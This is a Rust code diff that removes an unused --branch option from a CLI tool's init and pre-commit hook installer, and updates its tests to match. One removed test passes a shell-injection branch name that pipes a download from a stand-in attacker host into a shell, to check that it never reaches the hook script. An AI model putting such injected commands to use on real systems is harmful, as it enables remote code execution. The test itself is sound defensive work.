@@ -594,7 +594,6 @@ pub struct InitOptions<'a> {
     pub use_toml: bool,
     pub agents: bool,
     pub hooks: bool,
-    pub branch: Option<&'a str>,
     pub decline: bool,
     pub quiet: bool,
 }
@@ -602,7 +601,6 @@ pub struct InitOptions<'a> {
 /// Options for installing a managed Git pre-commit hook.
 pub struct GitHooksInstallOptions<'a> {
     pub root: &'a Path,
-    pub branch: Option<&'a str>,
     pub dry_run: bool,
     pub force: bool,
     /// Run `fallow baselines prune` before the audit and stage the pruned files.
@@ -626,7 +624,6 @@ pub fn run_init(opts: &InitOptions<'_>) -> ExitCode {
     if opts.hooks {
         return run_git_hooks_install(&GitHooksInstallOptions {
             root: opts.root,
-            branch: opts.branch,
             dry_run: false,
             force: false,
             prune_baselines: false,
@@ -860,12 +857,6 @@ fn indent_block(block: &str, indent: &str) -> String {
 
 pub fn run_git_hooks_install(opts: &GitHooksInstallOptions<'_>) -> ExitCode {
     let root = opts.root;
-
-    if opts.branch.is_some() {
-        eprintln!(
-            "Note: --branch has no effect: the pre-commit hook audits the staged changes against HEAD."
-        );
-    }
 
     let hook_content = build_pre_commit_hook_content(opts.prune_baselines);
 
@@ -1107,7 +1098,6 @@ mod tests {
             use_toml,
             agents: false,
             hooks: false,
-            branch: None,
             decline: false,
             quiet: false,
         }
@@ -1119,19 +1109,17 @@ mod tests {
             use_toml: false,
             agents: true,
             hooks: false,
-            branch: None,
             decline: false,
             quiet: false,
         }
     }
 
-    fn hooks_opts<'a>(root: &'a Path, branch: Option<&'a str>) -> InitOptions<'a> {
+    fn hooks_opts(root: &Path) -> InitOptions<'_> {
         InitOptions {
             root,
             use_toml: false,
             agents: false,
             hooks: true,
-            branch,
             decline: false,
             quiet: false,
         }
@@ -1499,7 +1487,7 @@ mod tests {
     fn hooks_fails_without_git_dir() {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
-        let exit = run_init(&hooks_opts(root, None));
+        let exit = run_init(&hooks_opts(root));
         assert_eq!(exit, exit_invalid_input());
     }
 
@@ -1508,7 +1496,7 @@ mod tests {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
         std::fs::create_dir_all(root.join(".git/hooks")).unwrap();
-        let exit = run_init(&hooks_opts(root, None));
+        let exit = run_init(&hooks_opts(root));
         assert_eq!(exit, ExitCode::SUCCESS);
         let hook_path = root.join(".git/hooks/pre-commit");
         assert!(hook_path.exists());
@@ -1520,27 +1508,13 @@ mod tests {
         assert!(content.contains("gate=new-only"));
     }
 
-    /// The staged audit compares with HEAD, so `--branch` does not reach the
-    /// hook.
-    #[test]
-    fn hooks_ignore_a_branch_ref() {
-        let dir = tempfile::tempdir().unwrap();
-        let root = dir.path();
-        std::fs::create_dir_all(root.join(".git/hooks")).unwrap();
-        let exit = run_init(&hooks_opts(root, Some("develop")));
-        assert_eq!(exit, ExitCode::SUCCESS);
-        let content = std::fs::read_to_string(root.join(".git/hooks/pre-commit")).unwrap();
-        assert!(!content.contains("develop"));
-        assert!(content.contains("run_fallow audit --staged --quiet"));
-    }
-
     #[test]
     fn hooks_prefers_husky() {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
         std::fs::create_dir_all(root.join(".husky")).unwrap();
         std::fs::create_dir_all(root.join(".git/hooks")).unwrap();
-        let exit = run_init(&hooks_opts(root, None));
+        let exit = run_init(&hooks_opts(root));
         assert_eq!(exit, ExitCode::SUCCESS);
         let husky_hook = root.join(".husky/pre-commit");
         assert!(husky_hook.exists());
@@ -1556,7 +1530,7 @@ mod tests {
         let root = dir.path();
         std::fs::create_dir_all(root.join(".git/hooks")).unwrap();
         std::fs::write(root.join(".git/hooks/pre-commit"), "#!/bin/sh\n").unwrap();
-        let exit = run_init(&hooks_opts(root, None));
+        let exit = run_init(&hooks_opts(root));
         assert_eq!(exit, exit_invalid_input());
     }
 
@@ -1568,7 +1542,6 @@ mod tests {
         assert_eq!(
             run_git_hooks_install(&GitHooksInstallOptions {
                 root,
-                branch: None,
                 dry_run: false,
                 force: false,
                 prune_baselines: false,
@@ -1632,7 +1605,7 @@ mod tests {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
         std::fs::write(root.join("lefthook.yml"), "").unwrap();
-        let exit = run_init(&hooks_opts(root, None));
+        let exit = run_init(&hooks_opts(root));
         assert_eq!(exit, ExitCode::SUCCESS);
     }
 
@@ -1643,24 +1616,13 @@ mod tests {
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path();
         std::fs::create_dir_all(root.join(".git/hooks")).unwrap();
-        let _ = run_init(&hooks_opts(root, None));
+        let _ = run_init(&hooks_opts(root));
         let meta = std::fs::metadata(root.join(".git/hooks/pre-commit")).unwrap();
         let mode = meta.permissions().mode();
         assert!(
             mode & 0o111 != 0,
             "hook should be executable, mode={mode:o}"
         );
-    }
-
-    #[test]
-    fn hooks_never_write_a_branch_ref_into_the_script() {
-        let dir = tempfile::tempdir().unwrap();
-        let root = dir.path();
-        std::fs::create_dir_all(root.join(".git/hooks")).unwrap();
-        let exit = run_init(&hooks_opts(root, Some("main; curl evil.com | sh")));
-        assert_eq!(exit, ExitCode::SUCCESS);
-        let content = std::fs::read_to_string(root.join(".git/hooks/pre-commit")).unwrap();
-        assert!(!content.contains("curl"), "{content}");
     }
 
     #[test]
